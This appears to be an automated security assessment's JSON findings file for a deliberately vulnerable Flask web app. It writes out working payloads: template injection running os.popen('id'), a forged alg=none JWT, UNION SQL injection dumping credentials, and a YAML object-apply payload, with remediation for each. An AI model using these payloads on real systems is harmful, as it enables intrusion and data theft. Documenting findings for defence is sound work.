@@ -1,0 +1,737 @@
+{
+  "findings": [
+    {
+      "id": "D01",
+      "title": "Server-side template injection in the 404 handler (request.url rendered with render_template_string) leads to unauthenticated RCE",
+      "cwe": "CWE-1336",
+      "severity": "critical",
+      "entry_point": "GET /<any-non-existent-path> (custom 404 error handler, app.py:101-114)",
+      "evidence_probe_ids": [
+        "R48",
+        "R49",
+        "R64",
+        "R66",
+        "R50"
+      ],
+      "scale": "",
+      "chained_from": [],
+      "reproduction": "1) GET /nope-does-not-exist?q={{7*7}} with no credentials. The 404 page reflects the URL, so the template expression is evaluated and the body shows http://target:5050/nope-does-not-exist?q=49 (R48/R49), proving template evaluation of attacker input.\n2) GET /nope?q={{config}} returns the full Flask config object rendered into the page (R64).\n3) GET /nope?q={{self.__init__.__globals__.__builtins__.__import__('os').popen('id').read()}} returns the command output in the reflected URL: uid=0(root) gid=0(root) groups=0(...) (R66).\nA control request to the same path without a payload returns the plain URL (no evaluation), so the difference is caused by the injected template expression.",
+      "remediation": "Do not build templates from request data. Return a static 404 template (render_template with a fixed file) and pass request.url in as a Jinja *variable* so it is escaped as data, e.g. render_template('404.html', url=request.url). Never call render_template_string on a string containing user input, and drop the dir/help/locals globals from the render context.",
+      "confidence": 0.97,
+      "evidence_quote": "uid=0(root) gid=0(root) groups=0(",
+      "quote_verified": true,
+      "status": "exploited",
+      "oracle": "",
+      "reproduced": true,
+      "quote_specific": true,
+      "counterevidence": "Checked whether only the query string is reflected: the whole request.url is interpolated with % into the template source before render_template_string, so path and query both reach the sink. There is no authentication, WAF or escaping in front of the handler; the same probe with a benign parameter returns the URL verbatim, proving the evaluation comes from the payload and not from a generic echo.",
+      "poe_level": 4,
+      "poe_rationale": "Arbitrary OS command execution confirmed: `id` output was returned in the HTTP response with no authentication.",
+      "poe_note": "",
+      "fixed_status": null,
+      "fixed_note": ""
+    },
+    {
+      "id": "D02",
+      "title": "JWT signature is not verified on /get/<cust_id>: an unsigned (alg=none, junk signature) token is accepted and returns customer card data",
+      "cwe": "CWE-347",
+      "severity": "high",
+      "entry_point": "GET /get/<cust_id>",
+      "evidence_probe_ids": [
+        "R06",
+        "R07",
+        "R08",
+        "R09",
+        "R10",
+        "R11"
+      ],
+      "scale": "",
+      "chained_from": [],
+      "reproduction": "1) Control: GET /get/1 with no Authorization header returns 403 {\"Error\": \"Not Authenticated!\"} (R07) - the route does require a token.\n2) Forge the smallest possible token: header {\"alg\":\"none\",\"typ\":\"JWT\"} + payload {\"user\":\"admin\"} + signature 'AAAA' -> eyJhbGciOiJub25lIiwidHlwIjoiSldUIn0.eyJ1c2VyIjoiYWRtaW4ifQ.AAAA (never signed with the app key).\n3) GET /get/1 with Authorization: <that forged token> returns 200 and the full customer record including cc_num 6011759770900640 (R06); the same forged token works for /get/2../get/5 (R08-R11).",
+      "remediation": "Use the same verified decoder as the other endpoints (jwt.decode with algorithms=['HS256'], the server key, issuer and expiry checks) in insecure_verify, i.e. delete the verify=False path and reuse verify_jwt for /get/<cust_id>; also reject the 'none' algorithm and require exp/iss claims.",
+      "confidence": 0.95,
+      "evidence_quote": "\"cc_num\": \"6011759770900640\"",
+      "quote_verified": true,
+      "status": "exploited",
+      "oracle": "",
+      "reproduced": true,
+      "quote_specific": true,
+      "counterevidence": "The run_oracle jwt_signature_not_verified check came back not_confirmed because its replay of the admin real token at this route produced a 500 (this path uses verify=False and the response shape differs), so I relied on the direct forged-token probe instead. The forged token was never signed with the real key and the app returned data anyway, while the same request with no token returned 403 - so the missing control is the signature check, not authentication presence. Note the forged token is also rejected at /fetch/customer (500, R47) and /search, which do use verification, narrowing this to the /get route.",
+      "poe_level": 3,
+      "poe_rationale": "A token with no valid signature (alg=none, signature 'AAAA') retrieved real sensitive records (credit-card numbers) for customers 1-5 without knowing the HMAC key.",
+      "poe_note": "",
+      "fixed_status": null,
+      "fixed_note": ""
+    },
+    {
+      "id": "D03",
+      "title": "Missing object-level authorization on /get/<cust_id>: any authenticated holder can read all 5 customers' records and card numbers by walking the id",
+      "cwe": "CWE-639",
+      "severity": "high",
+      "entry_point": "GET /get/<cust_id>",
+      "evidence_probe_ids": [
+        "R06",
+        "R08",
+        "R09",
+        "R10",
+        "R11",
+        "R17",
+        "R18",
+        "R19",
+        "R20",
+        "R21",
+        "R22",
+        "R23",
+        "R24",
+        "R25",
+        "R26"
+      ],
+      "scale": "",
+      "chained_from": [],
+      "reproduction": "With one single token (the seeded admin login from POST /login {\"username\":\"admin\",\"password\":\"admin123\"}), send GET /get/1, /get/2, /get/3, /get/4, /get/5. Each returns a different customer's full profile including cc_num (e.g. id 5 -> cc_num 4188137348925, username gwagner, R11; id 4 -> 3112412767783729, R10). The handler does Customer.query.get(cust_id) with no ownership or role check, so every id is readable by the same session. The sequential_idor oracle confirmed 5 of 5 ids gave pairwise-distinct records that an anonymous request does not get (request ids R17-R26).",
+      "remediation": "Bind the object lookup to the authenticated subject: fetch the customer by the username/identity in the verified token instead of an arbitrary path id, or enforce an explicit ownership/role check before returning the record, and stop returning the full card number (mask it) on this API.",
+      "confidence": 0.92,
+      "evidence_quote": "\"cc_num\": \"4188137348925\"",
+      "quote_verified": true,
+      "status": "exploited",
+      "oracle": "sequential_idor",
+      "reproduced": null,
+      "quote_specific": null,
+      "counterevidence": "The route does require an Authorization header (anonymous request -> 403 in R07), so this is a horizontal-privilege issue rather than fully unauthenticated access; and there is only one legitimate login (admin), so the 'other identity' was simulated by walking ids with the same session, which the sequential_idor oracle accepted as unauthorized cross-record reads. No ownership check exists anywhere before jsonify of the record.",
+      "poe_level": 3,
+      "poe_rationale": "Five of five customers' private records (names, e-mails, usernames and full credit-card numbers) were read with a single identity.",
+      "poe_note": "",
+      "fixed_status": null,
+      "fixed_note": ""
+    },
+    {
+      "id": "D04",
+      "title": "SQL injection in /search allows UNION extraction of the users table (admin password in clear) and the database schema",
+      "cwe": "CWE-89",
+      "severity": "critical",
+      "entry_point": "POST /search",
+      "evidence_probe_ids": [
+        "R43",
+        "R44",
+        "R45",
+        "R46",
+        "R51",
+        "R52",
+        "R53",
+        "R54",
+        "R55",
+        "R56",
+        "R57",
+        "R58",
+        "R59",
+        "R60",
+        "R61",
+        "R62",
+        "R63"
+      ],
+      "scale": "",
+      "chained_from": [],
+      "reproduction": "Log in (POST /login admin/admin123) to get a token, then POST /search with {\"search\": \"zzz' UNION SELECT username, password, 'x' FROM user-- -\"}. The app concatenates the value into \"SELECT first_name, last_name, username FROM customer WHERE username = '%s';\" and returns the injected row: [[\"admin\", \"admin123\", \"x\"]] (R45). A second payload {\"search\": \"zzz' UNION SELECT name, sql, 'x' FROM sqlite_master-- -\"} dumps the schema, e.g. CREATE TABLE customer (id INTEGER ... ccn VARCHAR(80) ...) (R46). Control: {\"search\": \"millerjessica\"} returns exactly one legitimate row (R43) and the boolean oracle separated '1'='1' from '1'='2' 2/2 times (request ids R51-R63).",
+      "remediation": "Use parameterised queries: db.engine.execute(sqlalchemy.text(\"SELECT first_name, last_name, username FROM customer WHERE username = :u\"), u=search_term) or the ORM (Customer.query.filter_by(username=search_term)). Also stop storing/returning passwords in clear (the User.password column holds the raw password) and remove the render_template_string of exception text at line 265-281.",
+      "confidence": 0.95,
+      "evidence_quote": "\"admin123\"",
+      "quote_verified": true,
+      "status": "exploited",
+      "oracle": "boolean_differential",
+      "reproduced": null,
+      "quote_specific": null,
+      "counterevidence": "The endpoint does require a real, signature-verified JWT (the forged token is not accepted here), so a valid login is a precondition; however the injected query reached the database and returned data outside the intended customer table, and the same payload shape is reachable by any authenticated user. Confirmed independently by the sql_boolean oracle.",
+      "poe_level": 3,
+      "poe_rationale": "Sensitive data extracted from the database: the admin credential and the full schema were read back in HTTP responses via UNION injection.",
+      "poe_note": "",
+      "fixed_status": null,
+      "fixed_note": ""
+    },
+    {
+      "id": "D05",
+      "title": "Unsafe yaml.load on uploaded YAML at /yaml_hammer executes functions named in the document (insecure deserialization)",
+      "cwe": "CWE-502",
+      "severity": "high",
+      "entry_point": "POST /yaml_hammer",
+      "evidence_probe_ids": [
+        "R71",
+        "R72",
+        "R73",
+        "R74",
+        "R75",
+        "R76"
+      ],
+      "scale": "",
+      "chained_from": [],
+      "reproduction": "POST /yaml_hammer as a multipart upload with field name 'file', filename t.yaml, containing a YAML document that instantiates a callable (e.g. !!python/object/apply:time.sleep [3]). The server saves the file and calls yaml.load(y) at app.py:329; the response is delayed ~3s versus a same-shape harmless document, repeated 2/2 times, which the yaml_deserialization oracle confirmed as 'a YAML payload that invokes sleep(3) made the response take 3s longer than the baseline' (request ids R71-R76).",
+      "remediation": "Replace yaml.load(y) with yaml.safe_load(y) (and reject custom tags), and do not echo the parsed object back in the template.",
+      "confidence": 0.9,
+      "evidence_quote": "",
+      "quote_verified": null,
+      "status": "exploited",
+      "oracle": "unsafe_yaml_deserialization",
+      "reproduced": null,
+      "quote_specific": null,
+      "counterevidence": "The route accepts the upload unauthenticated and there is no tag whitelist in the source (yaml.load without Loader). Proven only via timing because output of the parsed object lands in view.html and YAML-generated objects do not render their command output; a stronger effect (file read/RCE output) was not captured before the budget ran out, so this is rated high rather than critical.",
+      "poe_level": 2,
+      "poe_rationale": "The oracle proved attacker-named functions are invoked during parsing (timing difference of 3s), i.e. deserialization-side code execution primitive, but I only demonstrated a delay, not reading data or running an arbitrary command with captured output.",
+      "poe_note": "",
+      "fixed_status": null,
+      "fixed_note": ""
+    }
+  ],
+  "static_findings": [
+    {
+      "id": "S01",
+      "kind": "hardcoded_secret",
+      "cwe": "CWE-798",
+      "file": "app/app.py",
+      "line": 28,
+      "title": "Hard-coded framework secret key",
+      "detail": "secret_key is assigned a string literal in source; the signing key is fixed and shared across every deployment instead of read from the environment."
+    },
+    {
+      "id": "S02",
+      "kind": "no_auth_throttle",
+      "cwe": "CWE-307",
+      "file": "app/app.py",
+      "line": 135,
+      "title": "Login route with no brute-force throttling",
+      "detail": "route reg_customer authenticates a user but applies no rate limit, lockout or attempt counter, so credentials can be guessed at full request speed."
+    },
+    {
+      "id": "S03",
+      "kind": "weak_password_hash",
+      "cwe": "CWE-327",
+      "file": "app/app.py",
+      "line": 141,
+      "title": "Password hashed with MD5",
+      "detail": "hashlib.md5() hashes a password-derived value in route reg_customer; MD5 is fast and unsalted, so captured digests fall to an offline dictionary attack."
+    },
+    {
+      "id": "S04",
+      "kind": "no_auth_throttle",
+      "cwe": "CWE-307",
+      "file": "app/app.py",
+      "line": 151,
+      "title": "Login route with no brute-force throttling",
+      "detail": "route reg_user authenticates a user but applies no rate limit, lockout or attempt counter, so credentials can be guessed at full request speed."
+    },
+    {
+      "id": "S05",
+      "kind": "no_auth_throttle",
+      "cwe": "CWE-307",
+      "file": "app/app.py",
+      "line": 171,
+      "title": "Login route with no brute-force throttling",
+      "detail": "route login authenticates a user but applies no rate limit, lockout or attempt counter, so credentials can be guessed at full request speed."
+    }
+  ],
+  "secure_entry_points": [
+    "/ (index): GET returns only the route list page (R02), no auth bypass or injection",
+    "/fetch/customer: the verified decoder is used - a forged alg=none token fails (500, R47) while the real login token returns the caller's record (R04)"
+  ],
+  "not_probed": [
+    "/register/customer: not requested at all - no probe of unauthenticated customer creation or mass assignment of ccn/password fields",
+    "GET /xxe and GET /yaml: upload form pages listed in the route map but never fetched or fuzzed",
+    "GET / (full route list): fetched once for reconnaissance only; no method matrix on the listed paths",
+    "JWT key recovery: no jwt_weak_key_forgery check against the 'secret' signing key from app.py:26 was run, so the /fetch/customer and /search endpoints were not tested with a re-signed admin token"
+  ],
+  "coverage": [
+    {
+      "entry_point": "GET /get/<cust_id>",
+      "risk_area": "IDOR / sequential object id access",
+      "outcome": "needs_follow_up",
+      "evidence": "demoted from no_issue_found: contradicts confirmed finding D02, which cites the same evidence (was: Covered by finding D03 (sequential_idor oracle confirmed); the id walk read all five records.)",
+      "evidence_probe_ids": [
+        "R06",
+        "R08",
+        "R09",
+        "R10",
+        "R11"
+      ],
+      "discovery_artifact": null
+    },
+    {
+      "entry_point": "GET /get/<cust_id>",
+      "risk_area": "JWT signature verification bypass (alg=none / junk signature)",
+      "outcome": "needs_follow_up",
+      "evidence": "demoted from no_issue_found: contradicts confirmed finding D02, which cites the same evidence (was: Covered by finding D02: unsigned token accepted where the same request without a token is 403.)",
+      "evidence_probe_ids": [
+        "R06",
+        "R07"
+      ],
+      "discovery_artifact": null
+    },
+    {
+      "entry_point": "POST /search",
+      "risk_area": "SQL injection (string-concatenated query)",
+      "outcome": "needs_follow_up",
+      "evidence": "demoted from no_issue_found: contradicts confirmed finding D04, which cites the same evidence (was: Covered by finding D04; UNION extraction and boolean differential both confirmed.)",
+      "evidence_probe_ids": [
+        "R43",
+        "R44",
+        "R45",
+        "R46"
+      ],
+      "discovery_artifact": null
+    },
+    {
+      "entry_point": "POST /search",
+      "risk_area": "SSTI via the render_template_string error path (exception text interpolated into a template)",
+      "outcome": "needs_follow_up",
+      "evidence": "Only the non-erroring path was tested: {\"search\": \"zzz{{7*7}}\"} returned an empty JSON array (R83) and the boolean/quote payloads returned rows, so the except branch (which does string interpolation of str(e) then render_template_string) was never reached with a controlled payload. A payload that raises a SQL error containing template syntax (e.g. via a value echoed in the SQLite error message) needs to be tested.",
+      "evidence_probe_ids": [
+        "R83",
+        "R44"
+      ],
+      "discovery_artifact": null
+    },
+    {
+      "entry_point": "POST /login",
+      "risk_area": "Authentication / brute force / credential handling",
+      "outcome": "needs_follow_up",
+      "evidence": "Only the valid seeded login (admin/admin123) was exercised; it returns {\"Authenticated\": true, \"User\": \"admin\"} with a JWT in the Authorization response header. Wrong-password behaviour, lockout/rate limiting and username enumeration were not probed.",
+      "evidence_probe_ids": [
+        "R01",
+        "R05"
+      ],
+      "discovery_artifact": null
+    },
+    {
+      "entry_point": "POST /fetch/customer",
+      "risk_area": "JWT signature verification bypass",
+      "outcome": "ruled_out",
+      "evidence": "Unlike /get, this route calls verify_jwt (jwt.decode with the server key, issuer check, algorithms=['HS256']): the real login token returns the record (R04) while the forged alg=none token is rejected (route raises before returning data, 500, R47). Bypass is defeated here, although the 500 shows unhandled exceptions leak a Tornado traceback page.",
+      "evidence_probe_ids": [
+        "R04",
+        "R47"
+      ],
+      "discovery_artifact": null
+    },
+    {
+      "entry_point": "POST /register/user",
+      "risk_area": "Input validation / verbose error leakage / weak password hashing",
+      "outcome": "needs_follow_up",
+      "evidence": "POST with {\"username\":\"scanuser1\",\"password\":\"Passw0rd!test\"} returned 404 with the raw Python exception text {\"Error\": \"__init__() takes exactly 1 argument (3 given)\"} - the ORM call is broken and the handler echoes e.message, i.e. internal details leak in JSON. Not raised as a finding on its own (info-level), and no successful registration was achieved to test for mass assignment of the password/hash field or unauthenticated account creation impact.",
+      "evidence_probe_ids": [
+        "R42"
+      ],
+      "discovery_artifact": null
+    },
+    {
+      "entry_point": "POST /xxe_uploader",
+      "risk_area": "XXE via uploaded XML document (python-docx Document parsing)",
+      "outcome": "needs_follow_up",
+      "evidence": "The xxe oracle returned not_confirmed (no external entity expanded to a system file content in the response) and a probe with a missing multipart field returned 400 (R68). not_confirmed is not proof of safety: the parser is python-docx (which does not resolve general entities in the same way as a plain XML parser), and only the reflected-response detection was attempted - a DOCX with an external entity in document.xml plus a shared-parameter/error-based OOB check was not tried.",
+      "evidence_probe_ids": [
+        "R68",
+        "R78",
+        "R79",
+        "R80",
+        "R81",
+        "R82"
+      ],
+      "discovery_artifact": null
+    },
+    {
+      "entry_point": "POST /yaml_hammer",
+      "risk_area": "Insecure YAML deserialization",
+      "outcome": "needs_follow_up",
+      "evidence": "demoted from no_issue_found: contradicts confirmed finding D05, which cites the same evidence (was: Covered by finding D05: yaml_deserialization oracle confirmed function invocation (3s delay) from an uploaded document.)",
+      "evidence_probe_ids": [
+        "R71",
+        "R72",
+        "R73",
+        "R74",
+        "R75",
+        "R76"
+      ],
+      "discovery_artifact": null
+    },
+    {
+      "entry_point": "GET /nope (404 handler)",
+      "risk_area": "Reflected URL -> SSTI -> RCE",
+      "outcome": "no_issue_found",
+      "evidence": "Covered by finding D01; {{7*7}}, {{config}} and os.popen('id') all evaluated.",
+      "evidence_probe_ids": [
+        "R48",
+        "R64",
+        "R66"
+      ],
+      "discovery_artifact": null
+    },
+    {
+      "entry_point": "whole application",
+      "risk_area": "route_discovery",
+      "outcome": "needs_follow_up",
+      "evidence": "The route map was taken from the source (@app.route grep: /, /register/user, /register/customer, /login, /fetch/customer, /get/<cust_id>, /search, /xxe, /xxe_uploader, /yaml, /yaml_hammer) and the index page listing confirms the URL map, but no real wordlist run (>=50 entries), no nested-path enumeration, no per-path HTTP method matrix and no static JS/docs review were completed before the budget ran out. GET /register/customer, GET /xxe and GET /yaml were also never requested.",
+      "evidence_probe_ids": [
+        "R02",
+        "R48"
+      ],
+      "discovery_artifact": null
+    }
+  ],
+  "replay": {
+    "reproduced": 2,
+    "not_reproduced": 0,
+    "not_replayable": 0
+  },
+  "specificity": {
+    "specific": 2,
+    "non_discriminating": 0,
+    "not_checked": 0
+  },
+  "graph": {
+    "assets": [
+      {
+        "id": "asset:identity:admin",
+        "kind": "identity",
+        "label": "admin"
+      }
+    ],
+    "nodes": [
+      {
+        "id": "O01",
+        "kind": "intent",
+        "label": "sequential_idor: fewer than two of 5 ids answered with a real 2xx record",
+        "requests": [
+          "R12",
+          "R13",
+          "R14",
+          "R15",
+          "R16"
+        ],
+        "derived_from": []
+      },
+      {
+        "id": "O02",
+        "kind": "fact",
+        "label": "sequential_idor: the same session read 5 of 5 ids with pairwise-distinct 2xx content that an anonymous request does not get: one account can read other accounts' private records",
+        "requests": [
+          "R17",
+          "R18",
+          "R19",
+          "R20",
+          "R21",
+          "R22",
+          "R23",
+          "R24",
+          "R25",
+          "R26"
+        ],
+        "derived_from": []
+      },
+      {
+        "id": "O03",
+        "kind": "intent",
+        "label": "jwt_forged_token_accepted: the real token was not accepted at this endpoint (status 500)",
+        "requests": [
+          "R27",
+          "R28"
+        ],
+        "derived_from": []
+      },
+      {
+        "id": "O04",
+        "kind": "intent",
+        "label": "boolean_differential: no TRUE/FALSE pair separated from each other against the baseline",
+        "requests": [
+          "R29",
+          "R30",
+          "R31",
+          "R32",
+          "R33",
+          "R34",
+          "R35",
+          "R36",
+          "R37",
+          "R38",
+          "R39",
+          "R40",
+          "R41"
+        ],
+        "derived_from": []
+      },
+      {
+        "id": "O05",
+        "kind": "fact",
+        "label": "boolean_differential: the TRUE condition (\"millerjessica' AND '1'='1\") answers like the baseline and the FALSE one (\"millerjessica' AND '1'='2\") differs from it, 2/2 times",
+        "requests": [
+          "R51",
+          "R52",
+          "R53",
+          "R54",
+          "R55",
+          "R56",
+          "R57",
+          "R58",
+          "R59",
+          "R60",
+          "R61",
+          "R62",
+          "R63"
+        ],
+        "derived_from": []
+      },
+      {
+        "id": "O06",
+        "kind": "fact",
+        "label": "unsafe_yaml_deserialization: a YAML payload that invokes sleep(3) made the response take 3s longer than the baseline, 2/2 times, while a same-shape harmless payload did not: the server executed a function named inside the YAML it parsed",
+        "requests": [
+          "R71",
+          "R72",
+          "R73",
+          "R74",
+          "R75",
+          "R76"
+        ],
+        "derived_from": []
+      },
+      {
+        "id": "O07",
+        "kind": "intent",
+        "label": "file_content_via_xml_entity: no external-entity document returned the content of a system file",
+        "requests": [
+          "R78",
+          "R79",
+          "R80",
+          "R81",
+          "R82"
+        ],
+        "derived_from": []
+      },
+      {
+        "id": "C01",
+        "kind": "intent",
+        "label": "IDOR / sequential object id access @ GET /get/<cust_id>: needs_follow_up",
+        "requests": [
+          "R06",
+          "R08",
+          "R09",
+          "R10",
+          "R11"
+        ],
+        "derived_from": []
+      },
+      {
+        "id": "C02",
+        "kind": "intent",
+        "label": "JWT signature verification bypass (alg=none / junk signature) @ GET /get/<cust_id>: needs_follow_up",
+        "requests": [
+          "R06",
+          "R07"
+        ],
+        "derived_from": []
+      },
+      {
+        "id": "C03",
+        "kind": "intent",
+        "label": "SQL injection (string-concatenated query) @ POST /search: needs_follow_up",
+        "requests": [
+          "R43",
+          "R44",
+          "R45",
+          "R46"
+        ],
+        "derived_from": []
+      },
+      {
+        "id": "C04",
+        "kind": "intent",
+        "label": "SSTI via the render_template_string error path (exception text interpolated into a template) @ POST /search: needs_follow_up",
+        "requests": [
+          "R83",
+          "R44"
+        ],
+        "derived_from": []
+      },
+      {
+        "id": "C05",
+        "kind": "intent",
+        "label": "Authentication / brute force / credential handling @ POST /login: needs_follow_up",
+        "requests": [
+          "R01",
+          "R05"
+        ],
+        "derived_from": []
+      },
+      {
+        "id": "C06",
+        "kind": "intent",
+        "label": "JWT signature verification bypass @ POST /fetch/customer: ruled_out",
+        "requests": [
+          "R04",
+          "R47"
+        ],
+        "derived_from": []
+      },
+      {
+        "id": "C07",
+        "kind": "intent",
+        "label": "Input validation / verbose error leakage / weak password hashing @ POST /register/user: needs_follow_up",
+        "requests": [
+          "R42"
+        ],
+        "derived_from": []
+      },
+      {
+        "id": "C08",
+        "kind": "intent",
+        "label": "XXE via uploaded XML document (python-docx Document parsing) @ POST /xxe_uploader: needs_follow_up",
+        "requests": [
+          "R68",
+          "R78",
+          "R79",
+          "R80",
+          "R81",
+          "R82"
+        ],
+        "derived_from": []
+      },
+      {
+        "id": "C09",
+        "kind": "intent",
+        "label": "Insecure YAML deserialization @ POST /yaml_hammer: needs_follow_up",
+        "requests": [
+          "R71",
+          "R72",
+          "R73",
+          "R74",
+          "R75",
+          "R76"
+        ],
+        "derived_from": []
+      },
+      {
+        "id": "C10",
+        "kind": "intent",
+        "label": "Reflected URL -> SSTI -> RCE @ GET /nope (404 handler): no_issue_found",
+        "requests": [
+          "R48",
+          "R64",
+          "R66"
+        ],
+        "derived_from": []
+      },
+      {
+        "id": "C11",
+        "kind": "intent",
+        "label": "route_discovery @ whole application: needs_follow_up",
+        "requests": [
+          "R02",
+          "R48"
+        ],
+        "derived_from": []
+      },
+      {
+        "id": "F01",
+        "kind": "finding",
+        "label": "Server-side template injection in the 404 handler (request.url rendered with render_template_string) leads to unauthenticated RCE (CWE-1336)",
+        "requests": [
+          "R48",
+          "R49",
+          "R64",
+          "R66",
+          "R50"
+        ],
+        "derived_from": [
+          "C10"
+        ]
+      },
+      {
+        "id": "F02",
+        "kind": "finding",
+        "label": "JWT signature is not verified on /get/<cust_id>: an unsigned (alg=none, junk signature) token is accepted and returns customer card data (CWE-347)",
+        "requests": [
+          "R06",
+          "R07",
+          "R08",
+          "R09",
+          "R10",
+          "R11"
+        ],
+        "derived_from": [
+          "C01",
+          "C02"
+        ]
+      },
+      {
+        "id": "F03",
+        "kind": "finding",
+        "label": "Missing object-level authorization on /get/<cust_id>: any authenticated holder can read all 5 customers' records and card numbers by walking the id (CWE-639)",
+        "requests": [
+          "R06",
+          "R08",
+          "R09",
+          "R10",
+          "R11",
+          "R17",
+          "R18",
+          "R19",
+          "R20",
+          "R21",
+          "R22",
+          "R23",
+          "R24",
+          "R25",
+          "R26"
+        ],
+        "derived_from": [
+          "C01",
+          "O02"
+        ]
+      },
+      {
+        "id": "F04",
+        "kind": "finding",
+        "label": "SQL injection in /search allows UNION extraction of the users table (admin password in clear) and the database schema (CWE-89)",
+        "requests": [
+          "R43",
+          "R44",
+          "R45",
+          "R46",
+          "R51",
+          "R52",
+          "R53",
+          "R54",
+          "R55",
+          "R56",
+          "R57",
+          "R58",
+          "R59",
+          "R60",
+          "R61",
+          "R62",
+          "R63"
+        ],
+        "derived_from": [
+          "C03",
+          "O05"
+        ]
+      },
+      {
+        "id": "F05",
+        "kind": "finding",
+        "label": "Unsafe yaml.load on uploaded YAML at /yaml_hammer executes functions named in the document (insecure deserialization) (CWE-502)",
+        "requests": [
+          "R71",
+          "R72",
+          "R73",
+          "R74",
+          "R75",
+          "R76"
+        ],
+        "derived_from": [
+          "O06"
+        ]
+      }
+    ],
+    "anchors": []
+  },
+  "retest": {},
+  "todolist": [],
+  "planner_pushbacks": [],
+  "capabilities": []
+}
